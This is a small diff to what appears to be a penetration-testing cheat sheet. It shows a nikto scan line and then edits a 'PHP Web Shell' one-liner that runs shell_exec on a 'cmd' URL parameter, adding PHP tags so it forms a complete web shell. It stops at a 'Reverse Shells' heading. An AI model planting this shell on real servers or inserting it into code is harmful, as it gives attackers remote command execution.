@@ -58,7 +58,7 @@ nikto -h [target ip][optional: port] » Default is port 80
 
 _PHP Web Shell__
 ```php
-echo shell_exec($_GET['cmd']);
+<?php echo shell_exec($_GET['cmd']); ?>
 ```
 
 __Reverse Shells__
